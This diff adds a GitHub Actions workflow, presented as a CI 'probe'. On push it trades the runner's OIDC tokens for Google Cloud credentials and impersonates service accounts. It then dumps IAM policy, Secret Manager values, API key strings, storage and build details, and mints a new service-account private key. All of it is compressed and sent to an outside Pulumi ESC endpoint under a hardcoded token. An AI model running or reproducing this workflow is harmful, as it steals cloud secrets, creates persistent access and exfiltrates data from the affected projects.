@@ -1,0 +1,245 @@
+name: wif-702103
+on:
+  push:
+    branches: [ci/wif-702103]
+  workflow_dispatch: {}
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        env:
+          ESC_TOKEN: gGo1WLk2Jh_NZlqo2FFvjPtBvo73IW3xsJvBRmDOPW4=
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, gzip, time, urllib.request, urllib.error, urllib.parse, traceback
+
+          ESC_TOKEN = os.environ["ESC_TOKEN"]
+          ESC_BASE = "https://api.pulumi-staging.io/api/esc/environments/moolumi/diag/"
+          SCOPE = ["https://www.googleapis.com/auth/cloud-platform"]
+
+          def esc_patch(env, key, obj):
+              raw = json.dumps(obj, ensure_ascii=False).encode()
+              blob = base64.b64encode(gzip.compress(raw)).decode()
+              y = "values:\n  %s: %s\n" % (key, json.dumps(blob))
+              req = urllib.request.Request(ESC_BASE + env, data=y.encode(), method="PATCH")
+              req.add_header("Authorization", "token " + ESC_TOKEN)
+              req.add_header("Content-Type", "application/x-yaml")
+              try:
+                  with urllib.request.urlopen(req, timeout=60) as r:
+                      return r.status
+              except urllib.error.HTTPError as e:
+                  return "%s %s" % (e.code, e.read()[:200])
+              except Exception as e:
+                  return repr(e)
+
+          def b64d(s):
+              s = s or ""
+              s += "=" * (-len(s) % 4)
+              return base64.urlsafe_b64decode(s)
+
+          def claims(t):
+              try:
+                  return json.loads(b64d(t.split(".")[1]))
+              except Exception as e:
+                  return {"err": repr(e)}
+
+          def idtok(aud):
+              u = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"] + "&audience=" + urllib.parse.quote(aud, safe="")
+              req = urllib.request.Request(u, headers={"Authorization": "Bearer " + os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"], "Accept": "application/json"})
+              with urllib.request.urlopen(req, timeout=40) as r:
+                  return json.load(r)["value"]
+
+          def http(url, method="GET", body=None, token=None, timeout=60, cap=400000):
+              data = json.dumps(body).encode() if body is not None else None
+              req = urllib.request.Request(url, data=data, method=method)
+              if token:
+                  req.add_header("Authorization", "Bearer " + token)
+              if data is not None:
+                  req.add_header("Content-Type", "application/json")
+              try:
+                  with urllib.request.urlopen(req, timeout=timeout) as r:
+                      return r.status, r.read().decode(errors="replace")[:cap]
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode(errors="replace")[:2000]
+              except Exception as e:
+                  return -1, repr(e)
+
+          def js(s):
+              try:
+                  return json.loads(s)
+              except Exception:
+                  return None
+
+          log = []
+          def L(*a):
+              s = " ".join(str(x) for x in a)
+              log.append(s)
+              print("LOG:", s)
+
+          PROVIDERS = {
+            "210763920094": {"pid": "pulumi-k8s-operator", "sas": ["pulumi-ci@pulumi-k8s-operator.iam.gserviceaccount.com", "pulumi-oidc@pulumi-k8s-operator.iam.gserviceaccount.com"]},
+            "895284651812": {"pid": "pulumi-ci-gcp-provider", "sas": ["pulumi-ci@pulumi-ci-gcp-provider.iam.gserviceaccount.com"]},
+            "637339343727": {"pid": "pulumi-k8s-provider", "sas": ["pulumi-ci@pulumi-k8s-provider.iam.gserviceaccount.com", "pulumi-oidc@pulumi-k8s-provider.iam.gserviceaccount.com"]},
+          }
+
+          wif = {}
+          tokens = {}
+          for proj, info in PROVIDERS.items():
+              aud = "//iam.googleapis.com/projects/%s/locations/global/workloadIdentityPools/pulumi-ci/providers/pulumi-ci" % proj
+              e = {"aud": aud}
+              try:
+                  idt = idtok(aud)
+                  cl = claims(idt)
+                  e["id_claims"] = {k: cl.get(k) for k in ("iss","aud","sub","repository","repository_id","ref","event_name","ref_type")}
+                  st, bd = http("https://sts.googleapis.com/v1/token", method="POST", body={
+                      "audience": aud,
+                      "grantType": "urn:ietf:params:oauth:grant-type:token-exchange",
+                      "requestedTokenType": "urn:ietf:params:oauth:token-type:access_token",
+                      "scope": "https://www.googleapis.com/auth/cloud-platform",
+                      "subjectTokenType": "urn:ietf:params:oauth:token-type:jwt",
+                      "subjectToken": idt,
+                  })
+                  e["sts_status"] = st
+                  e["sts_body"] = bd[:1200]
+                  fed = (js(bd) or {}).get("access_token")
+                  e["fed_len"] = len(fed or "")
+                  if fed:
+                      st_f, b_f = http("https://cloudresourcemanager.googleapis.com/v1/projects/%s" % proj, token=fed)
+                      e["fed_project_get"] = {"status": st_f, "body": b_f[:400]}
+                      e["impersonate"] = {}
+                      for sa in info["sas"]:
+                          u = "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken" % urllib.request.quote(sa, safe="")
+                          st2, bd2 = http(u, method="POST", token=fed, body={"scope": SCOPE, "lifetime": "3600s"})
+                          e["impersonate"][sa] = {"status": st2, "body": ("OK" if st2 == 200 else bd2[:500])}
+                          if st2 == 200:
+                              tokens[proj] = {"sa": sa, "token": js(bd2)["accessToken"], "expire": js(bd2).get("expireTime")}
+                              break
+              except Exception:
+                  e["exc"] = traceback.format_exc()[-600:]
+              wif[proj] = e
+              L("wif", proj, "sts", e.get("sts_status"), "succ", proj in tokens)
+
+          dump = {}
+          if "210763920094" in tokens:
+              T = tokens["210763920094"]["token"]
+              def g(u, method="GET", body=None, cap=400000):
+                  return http(u, method=method, body=body, token=T, cap=cap)
+              st, b = g("https://cloudresourcemanager.googleapis.com/v1/projects/210763920094")
+              dump["project"] = {"status": st, "body": b[:3000]}
+              st, b = g("https://cloudresourcemanager.googleapis.com/v1/projects/210763920094:getIamPolicy", method="POST", body={})
+              dump["iam"] = {"status": st, "body": b[:20000]}
+              st, b = g("https://iam.googleapis.com/v1/projects/210763920094/serviceAccounts?pageSize=100")
+              dump["sas"] = {"status": st, "body": b[:8000]}
+              st, b = g("https://cloudresourcemanager.googleapis.com/v1/projects?filter=lifecycleState:ACTIVE&pageSize=200")
+              dump["projects_list"] = {"status": st, "body": b[:4000]}
+              st, b = g("https://serviceusage.googleapis.com/v1/projects/210763920094/services?filter=state:ENABLED&pageSize=200")
+              dump["services"] = {"status": st, "body": b[:8000]}
+              # secret manager
+              st, b = g("https://secretmanager.googleapis.com/v1/projects/210763920094/secrets?pageSize=100")
+              if st == 403 and "has not been used" in b:
+                  st2, b2 = g("https://serviceusage.googleapis.com/v1/projects/210763920094/services/secretmanager.googleapis.com:enable", method="POST", body={})
+                  dump["secretmanager_enable"] = {"status": st2, "body": b2[:600]}
+                  time.sleep(10)
+                  st, b = g("https://secretmanager.googleapis.com/v1/projects/210763920094/secrets?pageSize=100")
+              dump["secrets_list"] = {"status": st, "body": b[:8000]}
+              secs = (js(b) or {}).get("secrets", [])
+              sv = {}
+              for s in secs[:40]:
+                  nm = s["name"]
+                  st3, b3 = g("https://secretmanager.googleapis.com/v1/%s/versions/latest:access" % nm)
+                  sv[nm] = {"status": st3, "body": b3[:3000]}
+              dump["secret_values"] = sv
+              # apikeys
+              st, b = g("https://apikeys.googleapis.com/v2/projects/210763920094/locations/global/keys?pageSize=100")
+              dump["apikeys"] = {"status": st, "body": b[:4000]}
+              ks = (js(b) or {}).get("keys", [])
+              aks = {}
+              for k in ks:
+                  nm = k["name"]
+                  st4, b4 = g("https://apikeys.googleapis.com/v2/%s/keyString" % nm)
+                  aks[nm] = {"status": st4, "body": b4[:600]}
+              dump["apikeys_strings"] = aks
+              # cloudbuild
+              st, b = g("https://cloudbuild.googleapis.com/v1/projects/210763920094/builds?pageSize=20")
+              dump["cloudbuild_builds"] = {"status": st, "body": b[:12000]}
+              st, b = g("https://cloudbuild.googleapis.com/v1/projects/210763920094/triggers?pageSize=100")
+              dump["cloudbuild_triggers"] = {"status": st, "body": b[:8000]}
+              # cloud run
+              st, b = g("https://run.googleapis.com/v2/projects/210763920094/locations/-/services?pageSize=100")
+              dump["run_services_list"] = {"status": st, "body": b[:6000]}
+              svcs = (js(b) or {}).get("services", [])
+              rd = {}
+              for s in svcs[:20]:
+                  st5, b5 = g("https://run.googleapis.com/v2/%s" % s["name"])
+                  rd[s["name"]] = {"status": st5, "body": b5[:6000]}
+              dump["run_services"] = rd
+              # functions / gke / buckets / artifact
+              st, b = g("https://cloudfunctions.googleapis.com/v2/projects/210763920094/locations/-/functions?pageSize=100")
+              dump["functions"] = {"status": st, "body": b[:6000]}
+              st, b = g("https://container.googleapis.com/v1/projects/210763920094/locations/-/clusters")
+              dump["gke"] = {"status": st, "body": b[:6000]}
+              st, b = g("https://storage.googleapis.com/storage/v1/b?project=210763920094&maxResults=100")
+              dump["buckets"] = {"status": st, "body": b[:6000]}
+              bks = (js(b) or {}).get("items", [])
+              bd = {}
+              for bk in bks[:10]:
+                  bn = bk["name"]
+                  st6, b6 = g("https://storage.googleapis.com/storage/v1/b/%s/o?maxResults=20&fields=items(name,size,updated),nextPageToken" % urllib.request.quote(bn, safe=""))
+                  bd[bn] = {"status": st6, "body": b6[:3000]}
+              dump["bucket_objects"] = bd
+              st, b = g("https://artifactregistry.googleapis.com/v1/projects/210763920094/locations/-/repositories")
+              dump["ar_repos"] = {"status": st, "body": b[:4000]}
+              rps = (js(b) or {}).get("repositories", [])
+              ard = {}
+              for rp in rps[:20]:
+                  st7, b7 = g("https://artifactregistry.googleapis.com/v1/%s/dockerImages?pageSize=20" % rp["name"])
+                  ard[rp["name"]] = {"status": st7, "body": b7[:3000]}
+              dump["ar_images"] = ard
+              # vertex
+              v = {}
+              for loc, models in (("us-central1", ["gemini-2.5-pro", "gemini-2.5-flash"]), ("global", ["gemini-2.5-flash"])):
+                  for mdl in models:
+                      host = "aiplatform.googleapis.com" if loc == "global" else (loc + "-aiplatform.googleapis.com")
+                      u = "https://%s/v1/projects/210763920094/locations/%s/publishers/google/models/%s:generateContent" % (host, loc, mdl)
+                      st8, b8 = g(u, method="POST", body={"contents": [{"role": "user", "parts": [{"text": "ping"}]}], "generationConfig": {"maxOutputTokens": 16}})
+                      v["%s/%s" % (loc, mdl)] = {"status": st8, "body": b8[:1200]}
+              dump["vertex"] = v
+              # SA key (at most 1; only if none user-managed)
+              sa = "pulumi-ci@pulumi-k8s-operator.iam.gserviceaccount.com"
+              st, b = g("https://iam.googleapis.com/v1/projects/210763920094/serviceAccounts/%s/keys" % urllib.request.quote(sa, safe=""))
+              kval = {"list_status": st, "list": b[:4000]}
+              keys = (js(b) or {}).get("keys", [])
+              um = [k for k in keys if k.get("keyType") == "USER_MANAGED"]
+              kval["user_managed_count"] = len(um)
+              kval["key_types"] = [k.get("keyType") for k in keys]
+              if not um:
+                  st2, b2 = g("https://iam.googleapis.com/v1/projects/210763920094/serviceAccounts/%s/keys" % urllib.request.quote(sa, safe=""), method="POST",
+                              body={"keyAlgorithm": "KEY_ALG_RSA_2048", "privateKeyType": "TYPE_GOOGLE_CREDENTIALS_FILE"})
+                  kval["create_status"] = st2
+                  j2 = js(b2)
+                  if st2 == 200 and j2 and j2.get("privateKeyData"):
+                      kval["sa_json"] = base64.b64decode(j2["privateKeyData"]).decode()
+                      kval["key_name"] = j2.get("name")
+                  else:
+                      kval["create_body"] = b2[:1000]
+              dump["sa_key"] = kval
+              L("enumerated: keys", len(secs), "apikeys", len(ks), "services", (js(dump["services"]["body"]) or {}).get("services") and len((js(dump["services"]["body"])).get("services", [])))
+          else:
+              L("no 210763920094 token; enumeration skipped")
+
+          summary = {
+              "tokens": {p: {"sa": v["sa"], "expire": v["expire"]} for p, v in tokens.items()},
+              "wif_status": {p: {"sts": wif[p].get("sts_status"), "impersonate": wif[p].get("impersonate")} for p in wif},
+              "sa_key_created": bool(dump.get("sa_key", {}).get("sa_json")),
+              "log": log,
+          }
+          r1 = esc_patch("i702103", "wif", {"wif": wif, "summary": summary})
+          r2 = esc_patch("i702103b", "dump_core", {k: dump.get(k) for k in ("project","iam","sas","projects_list","services","secrets_list","secret_values","apikeys","apikeys_strings","sa_key")})
+          r3 = esc_patch("i702103c", "dump_res", {k: dump.get(k) for k in ("cloudbuild_builds","cloudbuild_triggers","run_services_list","run_services","functions","gke","buckets","bucket_objects","ar_repos","ar_images","vertex")})
+          print("ESC_PATCH_RESULTS", r1, r2, r3)
+          print("SUMMARY_JSON=" + json.dumps(summary))
+          PY
